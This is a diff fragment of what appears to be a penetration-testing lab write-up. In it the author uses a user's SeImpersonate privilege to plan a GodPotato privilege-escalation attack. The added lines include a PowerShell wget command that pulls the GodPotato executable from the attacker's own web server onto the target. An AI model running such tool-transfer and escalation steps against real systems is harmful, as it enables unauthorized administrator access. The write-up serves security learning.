@@ -352,3 +352,11 @@ This user has SeImpersonate so i can use my a potato attack to get administrator
 
 https://github.com/BeichenDream/GodPotato/releases
 
+```python
+PS C:\ProgramData> wget http://192.168.211.2/GodPotato-NET4.exe -o GodPotato-NET4.exe
+```
+
+Using a webserver on my machine ill transfer it to a writable dir
+
+```pytho
+```
